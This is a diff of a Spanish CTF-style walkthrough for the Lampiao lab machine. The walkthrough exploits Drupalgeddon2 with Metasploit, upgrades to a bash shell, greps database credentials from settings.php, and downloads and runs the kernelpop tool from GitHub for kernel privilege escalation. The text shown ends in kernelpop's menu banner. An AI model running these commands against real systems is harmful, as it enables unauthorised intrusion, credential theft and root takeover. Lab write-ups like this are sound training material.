@@ -10,39 +10,39 @@ Ejecutamos un scan con Openvas y encontramos una vulnerabilidad en Drupal:
 
 Con metasploit ejecutamos explotamos la vulnerabilidad:
 
-`use exploit/unix/webapp/drupal_drupalgeddon2`
-`show targets`
-`set TARGET 0`
+` use exploit/unix/webapp/drupal_drupalgeddon2`
+ `show targets`
+ `set TARGET 0`
  `set RHOST 172.31.255.137`
-`set RPORT 1898`
-`exploit`
-`shell`
+ `set RPORT 1898`
+ `exploit`
+ `shell`
 
 Ahora ya tenemos una shell con el usuario www-data, si queremos una shell con bash:
 
 `echo "import pty; pty.spawn('/bin/bash')" > /tmp/asdf.py`
+
 `python /tmp/asdf.py`
 
 Encontramos las credenciales de acceso del usuario de mysql en el siguiente fichero:
 
 `www-data@lampiao:/var/www/html$ cat sites/default/settings.php | grep username`
+
 `www-data@lampiao:/var/www/html$ cat sites/default/settings.php | grep password`
-
-Las credenciales son las siguientes:
-
-`drupaluser`
-`Virgulino`
 
 Iniciamos sesion con este usuario, pero no se encuentra dentro del usuario sudo. Así que escalaremos privilegios con un bug del kernel:
 
-`wget https://github.com/spencerdodd/kernelpop/archive/master.zip`
-`unzip master.zip`
-`cd kernelpop-master/`
-`python kernelpop.py`
+ `wget https://github.com/spencerdodd/kernelpop/archive/master.zip`
+
+ `unzip master.zip`
+
+ `cd kernelpop-master/`
+
+ `python kernelpop.py`
 
 Nos aparecera el siguiente menu:
 
-`	##########################`
+       `##########################`
 	`#  welcome to kernelpop  #`
 	`#                        #`
 	`# let's pop some kernels #`
